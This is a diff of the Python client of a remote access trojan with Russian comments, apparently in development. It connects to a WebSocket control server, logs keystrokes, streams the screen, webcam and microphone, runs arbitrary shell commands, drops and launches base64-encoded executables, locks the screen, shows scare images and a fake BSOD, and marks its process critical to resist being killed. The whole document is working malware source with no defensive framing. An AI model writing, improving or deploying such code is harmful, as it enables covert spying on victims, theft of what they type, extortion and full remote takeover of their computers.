@@ -39,9 +39,8 @@ try:
 except ImportError:
     HAVE_PIL = False
 
-print("[BOOT] Imports done.", flush=True)
+print(f"[BOOT] Imports done. PIL={HAVE_PIL}", flush=True)
 
-# --- КОНФИГ ---
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
 
@@ -56,7 +55,7 @@ def get_config():
 
 cfg = get_config()
 if not cfg: 
-    print("[FATAL] No config found. Build file is corrupted.", flush=True)
+    print("[FATAL] No config found.", flush=True)
     time.sleep(5)
     sys.exit(1)
 
@@ -67,7 +66,6 @@ CLIENT_ID = cfg.get("client_id", socket.gethostname().replace(" ", "_").lower())
 print(f"[BOOT] Server: {SERVER_WS}", flush=True)
 print(f"[BOOT] ID: {CLIENT_ID}", flush=True)
 
-# --- СОСТОЯНИЕ ---
 ws_conn = None
 ws_loop = None
 ws_lock = threading.Lock()
@@ -76,15 +74,20 @@ _send_queue = queue.Queue(maxsize=100)
 _stream_stop_event = threading.Event()
 _mic_stop_event = threading.Event()
 _cam_stop_event = threading.Event()
+_mic_thread = None
+_cam_thread = None
+_screen_thread = None
 
 _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
 _locker_window = None
 
-SCREAMER_B64 = "data:image/jpeg;base64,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"
+# --- ВШИТАЯ КАРТИНКА СКРИМЕРА ---
+SCREAMER_B64 = (
+    "data:image/jpeg;base64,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"
+)
 
-# --- ОТПРАВКА ---
 def _ensure_sender():
     if not hasattr(_ensure_sender, "thread") or not _ensure_sender.thread.is_alive():
         t = threading.Thread(target=_sender_loop, daemon=True)
@@ -128,7 +131,6 @@ def send_ws_bin_direct(payload):
     except Exception:
         return False
 
-# --- ЭФФЕКТЫ ---
 def effect_shake(duration=5):
     if sys.platform != "win32": return
     def _shake():
@@ -189,7 +191,6 @@ def effect_bsod(duration=5):
         except: pass
     threading.Thread(target=_show, daemon=True).start()
 
-# --- ЗВУК ---
 def set_system_mute(mute=True):
     if AudioUtilities:
         try:
@@ -204,9 +205,10 @@ def set_system_mute(mute=True):
         except: pass
     return False
 
-# --- СКРИМЕР ---
 def run_screamer():
-    if not HAVE_TK: return
+    if not HAVE_TK: 
+        print("[SCREAMER] tkinter not available", flush=True)
+        return
     def _show():
         try:
             root = tk.Tk()
@@ -216,30 +218,34 @@ def run_screamer():
             if winsound:
                 try: winsound.Beep(2500, 800)
                 except: pass
-                
+
             shown = False
             if HAVE_PIL:
                 try:
-                    b64 = SCREAMER_B64.split(",", 1)[1]
-                    img = Image.open(io.BytesIO(base64.b64decode(b64)))
+                    raw_b64 = SCREAMER_B64.split(",", 1)[1] if "," in SCREAMER_B64 else SCREAMER_B64
+                    raw = base64.b64decode(raw_b64)
+                    img = Image.open(io.BytesIO(raw))
+                    img.load()
+                    img = img.convert("RGB")
                     img = img.resize((root.winfo_screenwidth(), root.winfo_screenheight()), Image.Resampling.LANCZOS)
                     photo = ImageTk.PhotoImage(img)
                     lbl = tk.Label(root, image=photo, bg="black")
                     lbl.image = photo
                     lbl.pack(expand=True)
                     shown = True
+                    print("[SCREAMER] image shown", flush=True)
                 except Exception as e:
-                    print(f"[SCREAMER] Error: {e}")
-                    
+                    print(f"[SCREAMER] PIL error: {e}", flush=True)
+
             if not shown:
                 tk.Label(root, text="БУ!", fg="white", bg="black", font=("Arial", 200, "bold")).pack(expand=True)
-                
+
             root.after(3000, root.destroy)
             root.mainloop()
-        except: pass
+        except Exception as e:
+            print(f"[SCREAMER] fatal: {e}", flush=True)
     threading.Thread(target=_show, daemon=True).start()
 
-# --- ВИНЛОКЕР ---
 REAPER_ASCII = """
            ;::::;
            ;::::; :;
@@ -391,7 +397,6 @@ def unlock_locker():
         except: pass
         _locker_window = None
 
-# --- ЗАЩИТА ---
 def make_critical():
     if sys.platform != "win32": return
     try:
@@ -426,7 +431,6 @@ def kill_rat():
     except: pass
     os._exit(0)
 
-# --- СИСТЕМА ---
 def sys_info(cmd):
     if not psutil:
         send_ws_json({"type": "log", "text": "pip install psutil"})
@@ -460,27 +464,22 @@ def run_file_b64(filename, b64data):
     try:
         b64data = "".join(b64data.split())
         raw = base64.b64decode(b64data, validate=True)
-        
         path = os.path.join(tempfile.gettempdir(), filename)
         with open(path, "wb") as f:
             f.write(raw)
-        
         if not os.path.exists(path) or os.path.getsize(path) == 0:
             send_ws_json({"type": "log", "text": f"[FILE] файл не записался: {path}"})
             return
-        
         ext = os.path.splitext(filename)[1].lower()
         if ext == ".exe":
             flags = getattr(subprocess, "CREATE_NO_WINDOW", 0) | getattr(subprocess, "DETACHED_PROCESS", 0)
             subprocess.Popen([path], creationflags=flags, close_fds=True)
         else:
             os.startfile(path)
-        
         send_ws_json({"type": "log", "text": f"[FILE] запущен: {filename} ({len(raw)} байт)"})
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
 
-# --- КЕЙЛОГГЕР ---
 def start_keylogger():
     global _kl_running, _kl_hook
     if keyboard is None:
@@ -514,7 +513,7 @@ def stop_keylogger():
             except: pass
     _kl_hook = None
     _kl_buffer.clear()
-    send_ws_json({"type": "log", "text": "[KL] остановлен, буфер очищен."})
+    send_ws_json({"type": "log", "text": "[KL] остановлен."})
 
 def kl_flush_worker():
     global _kl_buffer
@@ -530,12 +529,15 @@ def kl_flush_worker():
 
 threading.Thread(target=kl_flush_worker, daemon=True).start()
 
-# --- СТРИМИНГ (С BACKPRESSURE) ---
-def stream_screen(fps=15, quality=50, maxw=960):
+def _kill_thread(ev, thr):
+    ev.set()
+    if thr and thr.is_alive():
+        thr.join(timeout=1.0)
+
+def stream_screen(fps=15, quality=45, maxw=854):
     if not cv2 or not np: return
     try: import mss
     except ImportError: return
-    
     _stream_stop_event.clear()
     try:
         with mss.mss() as sct:
@@ -557,50 +559,60 @@ def stream_screen(fps=15, quality=50, maxw=960):
                         last_send = time.time()
                 dt = time.time() - t0
                 if interval - dt > 0: time.sleep(interval - dt)
-    except Exception: pass
+    except Exception as e:
+        print(f"[SCREEN] error: {e}", flush=True)
 
 def stream_webcam():
     if not cv2: return
     _cam_stop_event.clear()
     cap = cv2.VideoCapture(0, cv2.CAP_DSHOW)
     if not cap.isOpened(): cap = cv2.VideoCapture(0)
-    if not cap.isOpened(): return
+    if not cap.isOpened(): 
+        send_ws_json({"type": "log", "text": "[CAM] не открылась"})
+        return
     cap.set(cv2.CAP_PROP_FRAME_WIDTH, 320)
     cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 240)
     cap.set(cv2.CAP_PROP_FPS, 15)
     cap.set(cv2.CAP_PROP_BUFFERSIZE, 1)
-    
     for _ in range(5): cap.read()
-    
     try:
         while not _cam_stop_event.is_set():
             ret, frame = cap.read()
             if not ret:
                 time.sleep(0.01)
                 continue
-            ok, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 45])
+            ok, buf = cv2.imencode(".jpg", frame, [int(cv2.IMWRITE_JPEG_QUALITY), 40])
             if ok:
                 if not send_ws_bin_direct(b"WEBCAM:" + buf.tobytes()):
                     time.sleep(0.02)
-    except: pass
+    except Exception as e:
+        print(f"[CAM] error: {e}", flush=True)
     finally: cap.release()
 
 def stream_mic():
-    if sd is None: return
+    if sd is None: 
+        send_ws_json({"type": "log", "text": "[MIC] sounddevice not installed"})
+        return
     _mic_stop_event.clear()
-    
+    TARGET_RATE = 48000
     mic_queue = queue.Queue(maxsize=8)
-    
+
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
         try:
-            pcm = (indata * 32767).astype(np.int16).tobytes()
+            pcm = (indata * 32767).astype(np.int16)
+            if TARGET_RATE != 44100:
+                n_out = int(len(pcm) * TARGET_RATE / 44100)
+                x_old = np.linspace(0, 1, len(pcm), endpoint=False)
+                x_new = np.linspace(0, 1, n_out, endpoint=False)
+                pcm = np.interp(x_new, x_old, pcm).astype(np.int16)
+            raw = pcm.tobytes()
             if mic_queue.full():
                 try: mic_queue.get_nowait()
                 except: pass
-            mic_queue.put_nowait(pcm)
+            mic_queue.put_nowait(raw)
         except: pass
-    
+
     def _mic_sender():
         while not _mic_stop_event.is_set():
             try:
@@ -609,16 +621,15 @@ def stream_mic():
                     time.sleep(0.01)
             except queue.Empty: continue
             except: pass
-    
+
     threading.Thread(target=_mic_sender, daemon=True).start()
-    
     try:
         with sd.InputStream(channels=1, samplerate=44100, dtype="int16",
                             callback=callback, blocksize=512, latency='low'):
             while not _mic_stop_event.is_set(): time.sleep(0.1)
-    except: pass
+    except Exception as e:
+        print(f"[MIC] error: {e}", flush=True)
 
-# --- КОМАНДЫ ---
 def _run_cmd_shell(cmd):
     try:
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
@@ -635,8 +646,8 @@ def handle_command(cmd):
     if name == "stream":
         p = args.split()
         fps = int(p[0]) if len(p) > 0 and p[0].isdigit() else 15
-        qual = int(p[1]) if len(p) > 1 and p[1].isdigit() else 50
-        maxw = int(p[2]) if len(p) > 2 and p[2].isdigit() else 960
+        qual = int(p[1]) if len(p) > 1 and p[1].isdigit() else 45
+        maxw = int(p[2]) if len(p) > 2 and p[2].isdigit() else 854
         _stream_stop_event.set()
         time.sleep(0.2)
         threading.Thread(target=stream_screen, args=(fps, qual, maxw), daemon=True).start()
@@ -694,7 +705,6 @@ def handle_command(cmd):
     else:
         threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
 
-# --- СОЕДИНЕНИЕ ---
 async def connect():
     global ws_conn, ws_loop
     ws_loop = asyncio.get_running_loop()
